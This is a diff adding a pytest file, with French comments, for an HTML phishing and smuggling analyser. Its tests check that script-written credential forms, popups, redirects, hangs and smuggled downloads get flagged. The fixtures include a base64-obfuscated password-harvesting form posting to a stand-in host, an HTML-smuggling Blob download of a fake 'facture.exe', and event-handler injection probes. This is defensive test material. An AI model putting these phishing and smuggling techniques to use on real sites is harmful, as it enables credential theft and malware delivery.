@@ -1,0 +1,105 @@
+# SPDX-FileCopyrightText: 2026 GuatX
+# SPDX-License-Identifier: AGPL-3.0-or-later
+"""HTML soumis qui se construit tout seul : ce que ses scripts écrivent, embarquent,
+ouvrent ou téléchargent compte autant que son texte de départ."""
+from __future__ import annotations
+
+import base64
+
+import pytest
+
+render = pytest.importorskip("runner_analysis.render")
+pytestmark = pytest.mark.integration
+
+_KIT = ('<form action="https://collecte.example/p"><input type="password" name="password"></form>'
+        "<p>verify your account</p>")
+_HIDDEN = f"atob('{base64.b64encode(_KIT.encode()).decode()}')"
+
+
+def _judge(body: str, **options):
+    return render.render_html(f"<!doctype html><body><p>Bonjour</p><div id=h></div>{body}</body>", "job", **options)[0]
+
+
+@pytest.mark.parametrize("script", [
+    f"document.body.innerHTML = {_HIDDEN}",
+    f"const f = document.createElement('iframe'); f.srcdoc = {_HIDDEN}; document.body.append(f)",
+    f"h.attachShadow({{mode: 'closed'}}).innerHTML = {_HIDDEN}",
+], ids=["page", "iframe", "shadow fermé"])
+def test_a_kit_written_by_a_script_is_judged_like_a_plain_one(script):
+    result = _judge(f"<script>{script}</script>")
+    assert result.verdict == "malicious"
+    assert "Password input field" in {f.rule for f in result.static_findings}
+    assert [f["action"] for f in result.dom.forms] == ["https://collecte.example/p"]
+
+
+def test_a_kit_that_waits_is_seen(monkeypatch):
+    monkeypatch.setenv("OCULAR_CAPTURE_OBSERVE_S", "3")
+    assert _judge(f"<script>setTimeout(() => {{ document.body.innerHTML = {_HIDDEN} }}, 2000)</script>").verdict == "malicious"
+
+
+def test_a_popup_is_read_too():
+    result = _judge(f"<script>const w = window.open('about:blank'); w.document.body.innerHTML = {_HIDDEN}</script>")
+    assert result.verdict == "malicious" and result.dom.popups
+
+
+def test_a_file_made_by_the_page_is_recorded():
+    result = _judge("""<script>const a = document.createElement('a'); a.download = 'facture.exe';
+a.href = URL.createObjectURL(new Blob(['MZ' + 'x'.repeat(500)])); document.body.append(a); a.click()</script>""")
+    [file] = result.downloads
+    assert (file.filename, file.size, file.smuggled, file.executable, file.trigger) == ("facture.exe", 502, True, True, "page")
+    assert result.verdict == "suspicious"
+
+
+def test_what_a_script_erases_still_counts():
+    result = _judge(f"{_KIT}<script>document.body.innerHTML = '<p>Rien à voir</p>'</script>")
+    assert result.verdict == "malicious"
+
+
+def test_a_page_that_leaves_is_never_benign():
+    result = _judge("<script>location = 'https://suite.example/'</script>")
+    assert result.verdict == "unknown"
+    assert "https://suite.example/" in {entry.url for entry in result.network}
+
+
+def test_a_page_that_never_answers_is_never_benign():
+    result = _judge("<script>while (true) {}</script>", render_timeout_ms=2000)
+    assert (result.verdict, result.incomplete) == ("unknown", "page_unreadable")
+
+
+def test_freezing_afterwards_does_not_hide_a_file(monkeypatch):
+    monkeypatch.setenv("OCULAR_CAPTURE_OBSERVE_S", "1")
+    result = _judge("""<script>const a = document.createElement('a'); a.download = 'facture.exe';
+a.href = URL.createObjectURL(new Blob(['MZ'])); document.body.append(a); a.click();
+setTimeout(() => { while (true) {} }, 300)</script>""", render_timeout_ms=2000)
+    assert (result.verdict, result.incomplete) == ("suspicious", "page_unreadable")
+    assert [file.filename for file in result.downloads] == ["facture.exe"]
+
+
+def test_a_dead_browser_never_clears_a_page(monkeypatch):
+    monkeypatch.setenv("PLAYWRIGHT_BROWSERS_PATH", "/nulle-part")
+    result = _judge("")
+    assert (result.verdict, result.incomplete) == ("unknown", "browser_failed")
+
+
+@pytest.mark.parametrize("body", [
+    "<h1>Facture</h1><p>Merci de votre visite.</p>",
+    "<iframe src='https://carte.example/'></iframe><img src='https://images.example/a.png'>",
+    "<script>document.getElementById('h').textContent = new Date().getFullYear()</script>",
+], ids=["texte", "ressources distantes", "script ordinaire"])
+def test_an_honest_page_stays_benign(body):
+    result = _judge(body)
+    assert result.verdict == "benign" and result.incomplete is None
+    # Rien n'est compté deux fois : ni la page d'erreur du navigateur, ni le même code relu.
+    assert len({(f.rule, f.match) for f in result.static_findings}) == len(result.static_findings)
+
+
+@pytest.mark.parametrize("body, acts", [
+    ("<p>Merci, on se revoit bientôt, only you.</p><a href='https://a.example/'>lien</a>", False),
+    ("<SCRIPT src=x>", True),
+    ("<svg/onload=f()>", True),
+    ("<body onload" + " " * 100_000 + "=f()>", True),
+    ("<iframe srcdoc=x>", True),
+    ("<meta http-equiv=refresh content='5;url=x'>", True),
+])
+def test_only_an_inert_document_is_not_observed(body, acts):
+    assert bool(render._CAN_ACT_RE.search(body)) is acts
